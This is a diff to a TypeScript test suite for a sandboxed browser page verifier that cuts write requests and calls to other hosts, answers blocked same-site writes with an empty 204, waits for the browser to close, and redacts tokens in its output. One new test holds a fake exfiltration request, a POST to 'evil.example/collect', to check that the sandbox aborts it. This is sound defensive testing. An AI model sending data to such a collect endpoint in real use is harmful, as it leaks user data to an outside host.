@@ -152,7 +152,9 @@ describe("runVerify (fork snotra, VC1)", () => {
         { request: "https://demo.yvonnickfrin.page/v1/kv/state" },
       ],
     });
-    expect(trace.aborted).toContain("POST https://demo.yvonnickfrin.page/v1/ai/chat");
+    expect(trace.fulfilled.map((answer) => answer.request)).toEqual([
+      "POST https://demo.yvonnickfrin.page/v1/ai/chat",
+    ]);
     expect(trace.continued).toContain("GET https://demo.yvonnickfrin.page/v1/kv/state");
     expect(report.blocked).toEqual([{ host: "demo.yvonnickfrin.page", reason: "write", count: 1 }]);
   });
@@ -164,8 +166,47 @@ describe("runVerify (fork snotra, VC1)", () => {
         { worker: "https://demo.yvonnickfrin.page/data.json" },
       ],
     });
-    expect(trace.aborted).toEqual(["POST https://demo.yvonnickfrin.page/v1/kv/state"]);
+    expect(trace.fulfilled.map((answer) => answer.request)).toEqual([
+      "POST https://demo.yvonnickfrin.page/v1/kv/state",
+    ]);
+    expect(trace.aborted).toEqual([]);
     expect(report.blocked).toEqual([{ host: "demo.yvonnickfrin.page", reason: "write", count: 1 }]);
+  });
+
+  it("answers a cut write with an empty 204, so the page does not fail on it, and counts it", async () => {
+    const { report, trace } = await verify({
+      steps: [
+        {
+          request: "https://yvonnickfrin.page/v1/c/demo/kv/state",
+          method: "POST",
+          origin: "https://demo.yvonnickfrin.page",
+        },
+        { request: "https://demo.yvonnickfrin.page/form", method: "PUT" },
+        { request: "https://evil.example/collect", method: "POST" },
+      ],
+    });
+    expect(trace.fulfilled).toEqual([
+      {
+        request: "POST https://yvonnickfrin.page/v1/c/demo/kv/state",
+        status: 204,
+        // The page API lives on the base host: a cross-origin answer needs CORS.
+        headers: {
+          "access-control-allow-origin": "https://demo.yvonnickfrin.page",
+          "access-control-allow-credentials": "true",
+        },
+      },
+      { request: "PUT https://demo.yvonnickfrin.page/form", status: 204, headers: {} },
+    ]);
+    // Another host is still cut, not answered.
+    expect(trace.aborted).toEqual(["POST https://evil.example/collect"]);
+    expect(report.blocked).toEqual([
+      { host: "yvonnickfrin.page", reason: "write", count: 1 },
+      { host: "demo.yvonnickfrin.page", reason: "write", count: 1 },
+      { host: "evil.example", reason: "other_host", count: 1 },
+    ]);
+    expect(report.failedRequests).toEqual([]);
+    expect(report.consoleErrors).toEqual([]);
+    expect(report.status).toBe("ok");
   });
 
   it("cuts a WebSocket, and drops Chromium's log line for it", async () => {
@@ -253,6 +294,58 @@ describe("runVerify (fork snotra, VC1)", () => {
     });
     expect(report.consoleErrors).toEqual([{ kind: "console", text: "before the hang" }]);
     expect(trace.browserClosed).toBe(true);
+  });
+});
+
+describe("runVerify — browser close", () => {
+  const settledWithin = async (promise: Promise<void>, ms: number) => {
+    let settled = false;
+    void promise.then(() => {
+      settled = true;
+    });
+    await new Promise((resolve) => setTimeout(resolve, ms));
+    return settled;
+  };
+
+  it("hands back `closed`, settled only once the browser is really closed", async () => {
+    let finish = () => {};
+    const browser = fakeBrowser({
+      closeGate: new Promise<void>((resolve) => {
+        finish = resolve;
+      }),
+    });
+    const result = await runVerify({
+      url: PAGE,
+      launch: browser.launch,
+      allowed,
+      limits: defaults,
+      closeTimeoutMs: 10,
+    });
+    expect(result.report.status).toBe("ok");
+    expect(await settledWithin(result.closed, 30)).toBe(false);
+    finish();
+    await result.closed;
+    expect(browser.trace.browserClosed).toBe(true);
+  });
+
+  it("closes a browser whose launch ends past the deadline, and `closed` waits for it", async () => {
+    let start = () => {};
+    const started = new Promise<void>((resolve) => {
+      start = resolve;
+    });
+    const browser = fakeBrowser({});
+    const result = await runVerify({
+      url: PAGE,
+      launch: () => started.then(browser.launch),
+      allowed,
+      limits: { ...defaults, timeoutMs: 20 },
+      closeTimeoutMs: 10,
+    });
+    expect(result.report.status).toBe("timed_out");
+    expect(await settledWithin(result.closed, 30)).toBe(false);
+    start();
+    await result.closed;
+    expect(browser.trace.browserClosed).toBe(true);
   });
 });
 
@@ -393,6 +486,8 @@ describe("runVerify — output", () => {
             "open https://demo.yvonnickfrin.page/.well-known/canvas-drop/embed?t=cdl1.payload.sig",
         },
         { console: "token cdl1.payload.sig and cds1.other.sig" },
+        // Glued to a word character, out of reach of a word boundary.
+        { console: "t=x_cdl1.payload.sig and 9cds1.other.sig" },
         { pageError: "bad /.well-known/canvas-drop/embed" },
       ],
     });
